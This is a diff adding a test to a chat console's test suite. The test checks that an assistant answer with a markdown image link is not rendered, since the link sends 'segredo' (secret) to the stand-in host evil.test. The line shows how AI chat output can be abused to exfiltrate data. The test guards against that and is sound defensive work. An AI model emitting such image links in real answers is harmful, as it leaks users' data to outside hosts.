@@ -116,6 +116,14 @@ describe('Claude console', () => {
     expect(html).not.toContain('onerror');
   });
 
+  it('never loads images from an answer', async () => {
+    await openChat(detail({ messages: [{ id: 1, kind: 'assistant', body: 'veja ![foto](https://evil.test/x?d=segredo)', at: 1 }] }));
+    const box = document.querySelector('.claude-md')!;
+    expect(box.querySelector('img')).toBeNull();
+    expect(box.innerHTML).not.toContain('evil.test');
+    expect(box.textContent).toContain('foto');
+  });
+
   it('shows tool lines and errors', async () => {
     await openChat(detail({ messages: [
       { id: 1, kind: 'tool', body: JSON.stringify({ tool: 'Read', summary: 'a.ts', result: 'auto' }), at: 1 },
